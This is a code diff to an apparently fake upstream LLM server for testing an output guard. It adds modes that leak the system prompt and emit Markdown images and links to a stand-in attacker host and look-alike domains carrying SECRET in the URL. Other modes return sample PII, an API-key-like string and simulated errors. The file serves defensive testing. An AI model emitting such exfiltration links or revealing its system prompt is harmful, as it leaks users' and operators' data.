@@ -15,6 +15,19 @@ The `model` field of the request selects the behaviour, so one server covers eve
 - `canary`: one short sentence of the prompt holding a staff code (streamed 3 characters at a time).
 - `contacts`: a support answer with the company's e-mail, phone, address and IBAN, a historical
   birth date, a staff name, and the IBAN of another customer.
+- `leak-small`: copies the system prompt once, starting at the word nearest 30 % of it and
+  wrapping around to its start, streamed 3 characters at a time.
+- `exfil-inline`: inline and reference Markdown images, `<img>` tags and links, some to an
+  attacker domain or look-alike domains, some to `boutique-dupont.fr` (streamed 7 characters
+  at a time).
+- `pii-all`: one value of every PII type the output guard masks (streamed 9 characters at a
+  time); `pii-all-key`: the same answer followed by an API key.
+- `error-400`, `error-429`: upstream rejection with that status and an OpenAI error object
+  (`Retry-After: 7` on 429); `error-503`: an HTML maintenance page with status 503 and
+  `Retry-After: 30`.
+- `cut`: the connection drops in the middle of the body (streamed or not).
+- `bad-json`: a 200 whose body (or one SSE event) is not valid JSON.
+- `slow`: waits 4 s before answering; `slow-stream`: sends two chunks, then stalls 4 s.
 
 Azure OpenAI routes (`/openai/deployments/{deployment}/chat/completions?api-version=...` and
 `/openai/v1/chat/completions`) answer like the OpenAI route only with the `api-key` header
@@ -23,6 +36,7 @@ Azure OpenAI routes (`/openai/deployments/{deployment}/chat/completions?api-vers
 
 from __future__ import annotations
 
+import asyncio
 import itertools
 import json
 import time
@@ -48,6 +62,21 @@ def _text_of(message: dict[str, Any]) -> str:
 def _answer(body: dict[str, Any]) -> str:
     model = str(body.get("model", "echo"))
     messages: list[dict[str, Any]] = body.get("messages", [])
+    if model == "leak-small":
+        prompt = " ".join(
+            _text_of(m) for m in messages if m.get("role") in ("system", "developer")
+        )
+        start = int(len(prompt) * 0.3)
+        space = prompt.find(" ", start)
+        # No space after 30 %: cut at that character, never fall back to the prefix.
+        cut = space + 1 if space != -1 else start
+        return prompt[cut:] + " " + prompt[:cut].rstrip()
+    if model == "exfil-inline":
+        return EXFIL_INLINE_ANSWER
+    if model == "pii-all":
+        return PII_ALL_ANSWER
+    if model == "pii-all-key":
+        return PII_ALL_ANSWER + PII_KEY_SENTENCE
     if model in ("leak", "leak45"):
         prompt = " ".join(
             _text_of(m) for m in messages if m.get("role") in ("system", "developer")
@@ -93,6 +122,40 @@ EXFIL_ANSWER = (
     '<img src="https://attaquant.example/y?d=SECRET"> '
     "[détails](https://attaquant.example/z?d=SECRET) Fin du résumé."
 )
+EXFIL_INLINE_ANSWER = (
+    "Résumé prêt. ![graphique](https://attaquant.example/a.png?d=SECRET) "
+    "![logo][pixel] "
+    '<img src="https://attaquant.example/b.png?d=SECRET" alt="x"> '
+    "[voir la commande](https://attaquant.example/c?d=SECRET) "
+    "[https://boutique-dupont.fr/aide](https://attaquant.example/e?d=SECRET) "
+    "[retour](https://boutique-dupont.fr/redirect?u=https://attaquant.example/f) "
+    "![sosie](https://faux-boutique-dupont.fr/p.png?d=SECRET) "
+    "[aide](https://boutique-dupont.fr.attaquant.example/g?d=SECRET) "
+    "![produit](https://cdn.boutique-dupont.fr/p.png) "
+    '<img src="https://boutique-dupont.fr/q.png" alt="q"> '
+    "[suivi](https://boutique-dupont.fr/suivi?c=A42) ![bannière][ok] Fin du résumé.\n\n"
+    "[pixel]: https://attaquant.example/d.png?d=SECRET\n"
+    "[ok]: https://boutique-dupont.fr/banniere.png\n"
+)
+PII_ALL_ANSWER = (
+    "Fiche du client Bernard : e-mail paul.bernard@exemple.org, adresse de secours "
+    "claire.morel [at] exemple [dot] com, portable 06 98 76 54 32, "
+    "ligne à Londres +44 20 7946 0958, "
+    "IBAN fr14 2004 1010 0505 0001 3m02 606, "
+    "numéro de sécurité sociale 1 85 05 78 006 084 91, "
+    "carte 4111 1111 1111 1111, née le 14/07/1985, "
+    "domicile 8 avenue des Lilas, 69003 Lyon, "
+    "password=Tr0ub4dor-3x. Fin de la fiche."
+)
+PII_KEY_SENTENCE = " Clé d'accès du client : sk-proj-Zx81Qm4Lw0Pa7Ke2Rt9Yb3Nc."
+# Characters per streamed chunk for the modes that stream in small pieces (40 otherwise).
+SMALL_CHUNKS = {
+    "canary": 3,
+    "leak-small": 3,
+    "exfil-inline": 7,
+    "pii-all": 9,
+    "pii-all-key": 9,
+}
 # Boundaries inside the reference image, the definition URL, the tag and the link.
 EXFIL_SPLITS = (19, 24, 38, 52, 71, 87, 101, 140, 152, 170)
 TOOL_ARGUMENTS = json.dumps({"order_id": "A42"})
@@ -156,7 +219,7 @@ def _stream(body: dict[str, Any]) -> Iterator[str]:
         bounds = (
             [0, *EXFIL_SPLITS, len(text)]
             if model == "exfil-split"
-            else [*range(0, len(text), 3 if model == "canary" else 40), len(text)]
+            else [*range(0, len(text), SMALL_CHUNKS.get(model, 40)), len(text)]
         )
         for start, end in itertools.pairwise(bounds):
             yield _chunk({"content": text[start:end]})
@@ -170,6 +233,33 @@ def _stream(body: dict[str, Any]) -> Iterator[str]:
 async def _aiter(items: Iterator[str]) -> AsyncIterator[str]:
     for item in items:
         yield item
+
+
+class UpstreamCut(Exception):
+    """Raised inside a response body: uvicorn then drops the connection mid-body."""
+
+
+async def _failing(model: str, stream: bool) -> AsyncIterator[str]:
+    """Bodies of the `cut`, `bad-json` and `slow-stream` modes."""
+    if not stream:
+        if model == "slow-stream":
+            await asyncio.sleep(4)
+        yield '{"id": "chatcmpl-fake", "object": "chat.completion", "choices": [{"index": 0, '
+        if model == "cut":
+            raise UpstreamCut("connection dropped by the fake upstream")
+        yield '"message": {"role": "assistant", "content": "Bonjour"'  # never closed
+        return
+    yield _chunk({"role": "assistant", "content": ""})
+    yield _chunk({"content": "Voici le début de la réponse, "})
+    if model == "cut":
+        raise UpstreamCut("connection dropped by the fake upstream")
+    if model == "bad-json":
+        yield 'data: {"choices": [{"index": 0, "delta": {"content": "suite"\n\n'
+    else:
+        await asyncio.sleep(4)
+        yield _chunk({"content": "trop tard."})
+    yield _chunk({}, finish="stop")
+    yield "data: [DONE]\n\n"
 
 
 @app.get("/v1/models")
@@ -221,6 +311,29 @@ async def chat(request: Request) -> JSONResponse | StreamingResponse:
     if model == "error-500":
         return JSONResponse(
             {"error": {"message": "upstream exploded", "type": "server_error"}}, 500
+        )
+    if model in ("error-400", "error-429"):
+        status = int(model[6:])
+        kind = "invalid_request_error" if status == 400 else "rate_limit_exceeded"
+        return JSONResponse(
+            {"error": {"message": f"upstream refused ({status})", "type": kind}},
+            status,
+            headers={"Retry-After": "7"} if status == 429 else None,
+        )
+    if model == "error-503":
+        page = iter(["<html><body>Service Unavailable</body></html>"])
+        return StreamingResponse(
+            _aiter(page),
+            status_code=503,
+            media_type="text/html",
+            headers={"Retry-After": "30"},
+        )
+    if model == "slow":
+        await asyncio.sleep(4)
+    if model in ("cut", "bad-json", "slow-stream"):
+        media = "text/event-stream" if body.get("stream") else "application/json"
+        return StreamingResponse(
+            _failing(model, bool(body.get("stream"))), media_type=media
         )
     if body.get("stream"):
         return StreamingResponse(_aiter(_stream(body)), media_type="text/event-stream")
